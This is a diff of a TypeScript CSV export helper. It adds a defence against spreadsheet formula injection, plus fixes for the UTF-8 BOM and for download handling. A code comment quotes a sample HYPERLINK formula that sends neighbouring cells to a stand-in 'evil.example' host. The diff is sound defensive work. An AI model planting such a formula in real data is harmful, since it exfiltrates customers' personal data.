@@ -7,12 +7,31 @@ export interface CsvColumn<T> {
   value: (row: T) => unknown
 }
 
+// Characters a spreadsheet treats as the start of an expression. A cell
+// beginning with any of these is executed on open, not displayed.
+const FORMULA_PREFIX = /^[=+\-@\t\r]/
+
 // Quotes a field when it contains a comma, double-quote or newline, doubling
-// any embedded double-quotes. null/undefined become empty fields.
+// any embedded double-quotes, and neutralises spreadsheet formula injection.
+// null/undefined become empty fields.
+//
+// The quoting alone was RFC 4180 correct and still unsafe (CWE-1236). The
+// exported columns — customer name, email, phone — are written by whoever fills
+// in the public booking form, with no authentication anywhere in that path. A
+// name of `=HYPERLINK("https://evil.example/?d="&A2,"Refund")` sits in the
+// database until an admin presses "Export CSV" and opens the file, at which
+// point it runs on their machine and can exfiltrate neighbouring cells: the
+// names, emails and phone numbers of other customers. Quoting does not help —
+// the spreadsheet strips the quotes during import and evaluates afterwards.
+//
+// Prefixing with an apostrophe forces the cell to be read as text; the
+// apostrophe is a spreadsheet-level marker, not part of the value.
 function escapeField(value: unknown): string {
   if (value === null || value === undefined) return ''
 
-  const str = String(value)
+  let str = String(value)
+  if (FORMULA_PREFIX.test(str)) str = `'${str}`
+
   if (/[",\r\n]/.test(str)) {
     return `"${str.replace(/"/g, '""')}"`
   }
@@ -33,11 +52,21 @@ export function toCsv<T>(rows: T[], columns: CsvColumn<T>[]): string {
 export function downloadCsv(filename: string, csv: string): void {
   if (typeof document === 'undefined') return
 
-  const blob = new Blob([csv], { type: 'text/csv;charset=utf-8;' })
+  // The BOM is what tells Excel the file is UTF-8. Opening a .csv from disk,
+  // Excel ignores the Blob's charset and falls back to the system ANSI code
+  // page, so "José Gonçalves" arrived as "JosÃ© GonÃ§alves" — and the admin had
+  // no way to tell whether the data or the export was corrupt.
+  const blob = new Blob(['﻿', csv], { type: 'text/csv;charset=utf-8;' })
   const url = URL.createObjectURL(blob)
   const link = document.createElement('a')
   link.href = url
   link.download = filename
+  // Appended before clicking: a detached anchor works in Chromium but has
+  // historically been ignored by Firefox.
+  document.body.appendChild(link)
   link.click()
-  URL.revokeObjectURL(url)
+  document.body.removeChild(link)
+  // Deferred: revoking synchronously can cancel a download the browser has not
+  // started reading yet.
+  setTimeout(() => URL.revokeObjectURL(url), 0)
 }
